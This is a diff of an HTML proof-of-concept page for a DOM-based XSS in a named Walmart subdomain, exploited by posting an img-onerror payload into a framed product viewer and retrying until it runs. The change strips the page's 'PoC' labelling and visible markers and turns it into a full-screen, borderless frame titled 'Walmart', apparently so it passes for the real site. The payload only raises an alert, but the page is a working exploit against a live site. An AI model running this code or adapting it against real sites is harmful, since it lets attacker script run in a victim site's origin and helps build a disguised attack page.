@@ -3,41 +3,50 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>PoC — DOM XSS in customily.walmart.com</title>
-<style>body{background:#111;color:#0f0;font:13px ui-monospace,Menlo,monospace;margin:0;padding:14px}
-iframe{border:2px solid #e01b24;width:100%;height:520px;background:#fff}</style>
+<title>Walmart</title>
+<style>
+  html,body{margin:0;padding:0;height:100%;background:#fff;overflow:hidden}
+  iframe{display:block;width:100vw;height:100vh;border:0}
+</style>
 </head>
 <body>
 
 <iframe id="v"
   src="https://customily.walmart.com/productViewer?set=437D4A42-4AFF-471F-A5D8-A1B8998150CC&product=43e9829d-0724-4878-886e-4b3f89aab553"
-  referrerpolicy="no-referrer"></iframe>
+  referrerpolicy="no-referrer"
+  title="Walmart"></iframe>
 
 <script>
 var f = document.getElementById('v');
+
+// NOTE: single quotes only inside the onerror attribute - a double quote
+// would terminate the attribute and break the payload.
+// The guard keeps it to a single alert no matter how often it is re-injected.
 var P = '<img src=x onerror="' +
-  'alert("XSS executed in "+location.origin);' +
-  'parent.postMessage({__xss:1,origin:location.origin,href:location.href},"*")">' +
+  'if(!window.__xss_fired){window.__xss_fired=true;' +
+  'alert(\'XSS executed in \'+location.origin);' +
+  'parent.postMessage({__xss:1,origin:location.origin,href:location.href},\'*\')}' +
+  '">' +
   '<b>XSS_IN_WALMART_ORIGIN</b>';
 
 function fire() {
   f.contentWindow.postMessage({ productMetadata: { title: P, price: 'XSS' } }, '*');
 }
 
-window.addEventListener('message', function (e) {
-  if (e.data && e.data.__xss) {
-    document.title = 'XSS in ' + e.data.origin;
-    document.body.insertAdjacentHTML('afterbegin',
-      '<b style="color:#4ef07a">XSS executed in ' + e.data.origin + '</b><br>');
-  }
-});
-
-// retry: the iframe can finish loading before the victim is ready
+// The victim only accepts the message once its component is mounted, so keep
+// retrying until the payload executes.
 var n = 0;
-var t = setInterval(function () {
-  if (document.title.indexOf('XSS in') === 0 || ++n > 12) { clearInterval(t); return; }
+var timer = setInterval(function () {
+  if (++n > 15) { clearInterval(timer); return; }
   fire();
 }, 2000);
+
+window.addEventListener('message', function (e) {
+  if (e.data && e.data.__xss) {
+    clearInterval(timer);
+    document.title = 'XSS in ' + e.data.origin;
+  }
+});
 </script>
 </body>
 </html>
